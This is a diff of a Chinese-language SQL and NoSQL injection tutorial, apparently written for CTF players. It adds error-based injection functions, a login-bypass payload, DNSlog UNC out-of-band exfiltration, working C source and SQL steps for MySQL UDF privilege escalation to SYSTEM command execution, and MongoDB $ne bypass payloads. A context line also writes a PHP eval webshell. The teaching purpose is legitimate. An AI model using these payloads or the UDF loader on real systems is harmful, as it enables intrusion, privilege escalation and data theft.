@@ -34,7 +34,7 @@ SELECT * FROM users WHERE id = '1' AND name = '$name' ;
 1 union select 1,database(),3#
 ```
 
-然后就是跟着找库名表名字段名。就不多演示了。 有回显的情况下还可以报错注入和布尔注入，报错注入的话前提条件是应用会把报错信息（`$con->error` 或 `mysqli_error($con)`）打印出来。布尔注入的话也是基于要回显的情况然后比如说我们报表名，有一个表是叫flag然后你可以写条件判断语句看这个表是不是叫flag。令我印象比较深刻的是某次XCTF联赛关于PG数据库的布尔盲注，就是一个一个猜写条件语句看他字母的ascii是哪一个最后拼接这种一般可以写布尔盲注的脚本来解决。相信各位师傅也有而且让ai写也行，某包都能写吧。比如`if(database()='flag','ok','no')`
+然后就是跟着找库名表名字段名。就不多演示了。 有回显的情况下还可以报错注入和布尔注入，报错注入的话前提条件是应用会把报错信息（`$con->error` 或 `mysqli_error($con)`）打印出来。常用的报错函数除了floor那个还有`extractvalue(1,concat(0x7e,(database())))`和`updatexml(1,concat(0x7e,(database())),1)`，MySQL 5.1.5 往上都支持，比floor rand那个稳。另外有回显的登录口还有万能密码`' or 1=1#`这种经典中的经典。真碰上无回显无报错还有个带外的思路：Windows 下的 MySQL 可以用 UNC 路径把数据带出去（`\\dnslog地址\xx`），配合 DNSlog 平台收请求；Linux 上 MySQL 没有原生的带外手段，就只能老老实实布尔和时间盲注。布尔注入的话也是基于要回显的情况然后比如说我们报表名，有一个表是叫flag然后你可以写条件判断语句看这个表是不是叫flag。令我印象比较深刻的是某次XCTF联赛关于PG数据库的布尔盲注，就是一个一个猜写条件语句看他字母的ascii是哪一个最后拼接这种一般可以写布尔盲注的脚本来解决。相信各位师傅也有而且让ai写也行，某包都能写吧。比如`if(database()='flag','ok','no')`
 
 ## CRUD
 
@@ -159,7 +159,84 @@ select '<?php @eval($_POST[1]);?>' into outfile '/var/www/html/1.php';  #写shel
 
 `load_file()`读文件，`into outfile`写shell，还有个`dumpfile`它写进去不会自动补换行，写二进制或者单行内容用它。这几个的前提都是FILE权限加`@@secure_file_priv`放行，缺一个就是想peach。
 
-还有个mysql专属的姿势：数据目录下面`mysql/user.MYD`存的就是所有用户的密码哈希，配合`@@datadir`把路径拼出来，`load_file()`读出来丢hashcat（mode 300）慢慢解。不过条件也挺苛刻，得有FILE权限、secure_file_priv放行、还要知道数据目录在哪，而且MySQL 8把权限表塞进`mysql.ibd`了，所以这个姿势只在5.x上有，实战比较鸡肋，比赛里偶尔能碰见。
+## UDF提权
+
+上面写文件那个动作，很多时候最终目的就是挂UDF。UDF全称User Defined Function，MySQL支持加载一个动态库（Windows是.dll，Linux是.so），把库里导出的函数注册成SQL函数，注册完之后就能在SQL里直接调用它执行系统命令。所以整个利用的思考过程是这样的：我要在服务器上执行命令，MySQL本身没有执行命令的函数，但是它允许我加载任意一个动态库来扩展函数，那我写一个会调用系统命令的动态库给它加载不就完了。
+
+先看前置条件：
+
+```sql
+select version();      --确认版本和平台
+select user();         --root或者带FILE权限才有得玩
+select @@plugin_dir;   --动态库必须放在这个目录里，5.1以上才强制
+```
+
+MySQL 5.1以前.dll扔到系统PATH目录（比如C://Windows//System32）就行，5.1开始强制要求放在`@@plugin_dir`下，这个目录默认是`安装目录\lib\plugin`，不存在的话得先想办法把目录建出来（比如配合webshell mkdir），MySQL自己是不会帮你创建目录的。Windows下MySQL服务基本都是SYSTEM身份在跑的，所以UDF出来的命令执行就是SYSTEM，这也是它比一般webshell提权更香的原因。
+
+动态库的源码，核心就是注册一个`sys_eval`函数，把传进来的字符串丢给`_popen`执行再把结果带回来：
+
+```c
+#include <windows.h>
+#include <stdlib.h>
+#include <stdio.h>
+#include <string.h>
+#include <mysql.h>
+
+my_bool sys_eval_init(UDF_INIT *initid, UDF_ARGS *args, char *message) {
+    initid->max_length = 65535;
+    return 0;
+}
+
+char *sys_eval(UDF_INIT *initid, UDF_ARGS *args, char *result,
+               unsigned long *length, char *is_null, char *error) {
+    char buf[16384];
+    size_t len;
+    FILE *pipe;
+
+    if (args->arg_count < 1 || args->args[0] == NULL) {
+        *is_null = 1;
+        return NULL;
+    }
+
+    pipe = _popen(args->args[0], "r");
+    if (pipe == NULL) {
+        *is_null = 1;
+        return NULL;
+    }
+
+    len = fread(buf, 1, sizeof(buf) - 1, pipe);
+    buf[len] = '\0';
+    _pclose(pipe);
+
+    char *out = malloc(len + 1);
+    memcpy(out, buf, len + 1);
+    *length = len;
+    *is_null = 0;
+    return out;
+}
+```
+
+编译：Linux下`gcc -g -shared -fPIC -o udf.so udf.c`，Windows下用MinGW的`gcc -shared -o udf.dll udf.c -I"mysql头文件目录"`。不过一般不用自己编，sqlmap自带现成的`data/udf/mysql/windows/64/lib_mysqludf_sys.dll_`（后缀多了个下划线是被它的cloak工具混淆过的，拿`extra/cloak/cloak.py -d`解开就是能用的dll），里面除了sys_eval还有sys_exec、sys_get、sys_set这些。
+
+注册流程常规就是五步：
+
+```sql
+-- 1.把动态库写进 plugin 目录（dumpfile 写二进制不会补换行，hex 形式绕开文本限制）
+select 0x4d5a900003000000... into dumpfile 'D:////mysql////lib////plugin////udf.dll';
+
+-- 2.注册函数
+create function sys_eval returns string soname 'udf.dll';
+
+-- 3.执行命令
+select sys_eval('whoami');
+
+-- 4.删痕迹
+drop function sys_eval;
+```
+
+第3步执行出来如果是SYSTEM，那就是这台机的最终权限了。其实你用sqlmap的`--os-shell`去打MySQL，它背后自动做的就是这一套：把cloak里的动态库解密、写进plugin目录、注册sys_exec然后给你一个交互式命令行，所以手工走一遍的意义就是明白sqlmap帮你干了啥，以及自动化工具打不动的时候你还能手动来。
+
+有几个坑提一嘴：一是MySQL 8对plugin目录的校验更严了而且UDF本身也在被逐步弃用，5.x上玩得最多；二是`secure_file_priv`不放行的话写文件那步就直接死掉；三是plugin目录不存在时写文件会失败，得先靠别的洞把目录建出来。
 
 ## sqlmap的使用
 
@@ -275,3 +352,7 @@ halfversionedmorekeywords  ---内联注释
 ```
 
 然后就是这个tamper是可以自己写的而我们让ai写也行但是前提是我们需要知道怎么去绕过，是大小写呢还是双写呢，为啥这样可以绕过呢之类的会写的自己看那个脚本格式改就行了他就是把 payload 做了加工
+
+## NoSQL注入
+
+开头说了分sql和nosql两种，这里把nosql这半边补上，以MongoDB为例。它没有union和报错那一套，打法变成了操作符绕过：登录处后端如果这样写`db.users.find({user: username, pass: password})`而参数直接来自JSON请求体，那就可以传`{"user": {"$ne": ""}, "pass": {"$ne": ""}}`，意思是不等于空，直接返回第一条用户数据完成登录。还有`$gt`、`$regex`配合逐字符猜密码。PHP 老版本还能用数组传参`user[$ne]=&pass[$ne]=`达到同样效果。本质是把“数据”传成了“操作符”，跟 sql 注入把“数据”拼成“语句”是一个道理。判断的话看接口吃不吃 JSON body、报错里有没有 Mongo 的字段名，NoSQLMap 这类工具可以辅助。
